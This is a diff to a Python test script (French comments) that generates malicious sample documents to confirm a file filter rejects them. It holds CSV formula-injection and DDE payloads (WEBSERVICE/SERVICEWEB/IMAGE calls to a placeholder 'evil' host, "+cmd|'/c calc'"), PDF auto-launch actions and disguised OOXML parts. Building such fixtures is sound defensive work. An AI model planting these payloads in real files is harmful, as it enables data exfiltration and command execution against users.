@@ -232,10 +232,44 @@ def action(w, kind, key): w._root_object[NameObject('/OpenAction')] = Dictionary
 pdf('js.pdf', lambda w: action(w, '/JavaScript', '/JS'))
 pdf('piece.pdf', lambda w: w.add_attachment('a.exe', b'x'))
 pdf('auto.pdf', lambda w: action(w, '/URI', '/URI')); pdf('ok_blanc.pdf', lambda w: None)
+# Références indirectes : la valeur dangereuse est dans un autre objet.
+def indirect(w):
+    action(w, '/URI', '/URI'); root = w._root_object
+    root[NameObject('/OpenAction')] = w._add_object(root.raw_get('/OpenAction'))
+pdf('auto_indirect.pdf', indirect)
+def cible(w): w._root_object[NameObject('/A')] = DictionaryObject({NameObject('/S'): w._add_object(NameObject('/Launch'))})
+pdf('type_indirect.pdf', cible)
+# Du XML caché sous une extension d'image, de police ou d'imprimante.
+def cache(name, ext, data):
+    with zipfile.ZipFile(o + 'ok_somme.xlsx') as a, zipfile.ZipFile(o + name, 'w') as b:
+        for i in a.infolist():
+            d = a.read(i)
+            if i.filename == 'xl/_rels/workbook.xml.rels': d = d.replace(b'sheet1.xml', b'sheet1.' + ext)
+            if i.filename == 'xl/worksheets/sheet1.xml': b.writestr('xl/worksheets/sheet1.' + ext.decode(), data)
+            else: b.writestr(i.filename, d)
+piege = '<worksheet><f>WEBSERVICE("http://evil")</f></worksheet>'
+cache('xml_png.xlsx', b'png', piege.encode()); cache('xml_police.xlsx', b'odttf', b'\xef\xbb\xbf \n' + piege.encode())
+cache('xml_utf16.xlsx', b'fntdata', piege.encode('utf-16')); cache('ps.xlsx', b'png', b'%!PS-Adobe-3.0')
+# Attribut leurre de même nom dans un autre espace de noms.
+R = 'word/_rels/document.xml.rels'
+rel('ok_lien2.docx', RT.HYPERLINK)
+with zipfile.ZipFile(o + 'ok_lien2.docx') as z: brut = z.read(R)
+patch('ok_lien2.docx', 'leurre.docx', R, b'relationships/hyperlink"', b'relationships/image" xmlns:z="urn:z" z:Type="/hyperlink"')
+patch('ok_lien.docx', 'leurre_champ.docx', 'word/document.xml', b'<w:body>', b'<w:body><w:p><w:fldSimple w:instr="INCLUDEPICTURE &quot;http://evil&quot;" xmlns:z="urn:z" z:instr="PAGE"/></w:p>')
+# Espace de noms « Strict », et lien cliquable réutilisé comme image.
+patch('ok_lien.docx', 'strict.docx', 'word/document.xml', b'<w:body>', b'<w:body><w:p><b:blip xmlns:b="urn:b" xmlns:q="http://purl.oclc.org/ooxml/officeDocument/relationships" q:link="rId1"/></w:p>')
+rel('embed.docx', RT.HYPERLINK, 'a:blip', 'r:embed')
+# Formules dans un CSV, y compris en français et avec un séparateur choisi.
+for name, text in {
+    'f1.csv': 'a,b\n1,=WEBSERVICE("http://evil")\n', 'f2.csv': 'a;b\n1;=SERVICEWEB("http://evil")\n',
+    'f3.csv': 'sep=#\n1#=IMAGE("http://evil")\n', 'f4.csv': 'a,"=1+\nSERVICEWEB(""http://evil"")"\n',
+    'f5.csv': "+cmd|'/c calc'!A0\n", 'f6.csv': 'a\t@SERVICEWEB("x")\n', 'f7.csv': "='\\\\evil\\[a.xlsx]S'!A1\n",
+    'ok_nombres.csv': 'a,b\n-12.5,+33 6 00 00 00 00\nligne,"note (page 2), https://a"\n@nom,=\n',
+}.items(): open(o + name, 'w').write(text)
 """)
     assert r["outcome"] == "ok", r["stderr"]
     first = names(r)
-    assert all(n.startswith("ok_") for n in first) and len(first) == 4, (first, r["refused"])
+    assert all(n.startswith("ok_") for n in first) and len(first) == 6, (first, r["refused"])
     print(f"    ({len(r['refused'])} refus)", end="")
 
 
